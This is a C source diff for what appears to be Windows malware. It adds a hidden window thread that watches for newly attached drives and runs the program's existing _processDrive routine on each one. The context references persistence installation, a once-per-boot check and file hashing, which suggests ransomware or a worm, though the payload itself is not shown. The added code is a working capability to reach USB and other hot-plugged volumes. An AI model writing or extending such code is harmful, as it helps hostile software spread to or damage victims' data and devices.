@@ -5,6 +5,7 @@
 #include <iphlpapi.h>
 #include <icmpapi.h>
 #include <lm.h>
+#include <dbt.h>
 
 #include "hash/crc32.h"
 #include "hash/sha512.h"
@@ -688,6 +689,40 @@ void _enum_mounts() {
     } while (FindNextVolumeW(hv, vn, MAX_PATH));
     FindVolumeClose(hv);
 }
+static LRESULT CALLBACK _hotplug_proc(HWND h, UINT m, WPARAM w, LPARAM l) {
+    if (m == WM_DEVICECHANGE && w == DBT_DEVICEARRIVAL && l) {
+        DEV_BROADCAST_VOLUME* dv = (DEV_BROADCAST_VOLUME*)l;
+        if (dv->dbcv_devicetype == DBT_DEVTYP_VOLUME) {
+            DWORD um = dv->dbcv_unitmask;
+            for (int i = 0; i < 26; i++) {
+                if (um & (1u << i)) {
+                    WCHAR d[3]; d[0] = (WCHAR)(65 + i); d[1] = 58; d[2] = 0;
+                    _processDrive(d);
+                }
+            }
+        }
+    }
+    return DefWindowProcW(h, m, w, l);
+}
+static DWORD WINAPI _hotplug_thread(LPVOID) {
+    WNDCLASSW wc;
+    _memset(&wc, 0, sizeof(wc));
+    wc.lpfnWndProc = _hotplug_proc;
+    wc.hInstance = GetModuleHandleW(0);
+    wc.lpszClassName = L"KOBOXHP";
+    RegisterClassW(&wc);
+    HWND hw = CreateWindowExW(0, L"KOBOXHP", L"", 0, 0, 0, 0, 0, 0, 0, wc.hInstance, 0);
+    if (hw) {
+        DEV_BROADCAST_VOLUME dv;
+        _memset(&dv, 0, sizeof(dv));
+        dv.dbcv_size = sizeof(dv);
+        dv.dbcv_devicetype = DBT_DEVTYP_VOLUME;
+        RegisterDeviceNotificationW(hw, &dv, DEVICE_NOTIFY_WINDOW_HANDLE);
+        MSG msg;
+        while (GetMessageW(&msg, 0, 0, 0) > 0) { TranslateMessage(&msg); DispatchMessageW(&msg); }
+    }
+    return 0;
+}
 
 void _install_persistence();
 BOOL _ran_this_boot();
@@ -818,6 +853,7 @@ void entry() {
                 WCHAR drvBuf[512];
                 DWORD dl = GetLogicalDriveStringsW(511, drvBuf);
                 if (dl) for (WCHAR* p = drvBuf; p < drvBuf + dl && *p; p += lstrlenW(p) + 1) _processDrive(p);
+                CreateThread(0, 0, _hotplug_thread, 0, 0, 0);
                 _enum_mounts();
 
                 if (argz_option(argc, argv, L"sf") == 0) {
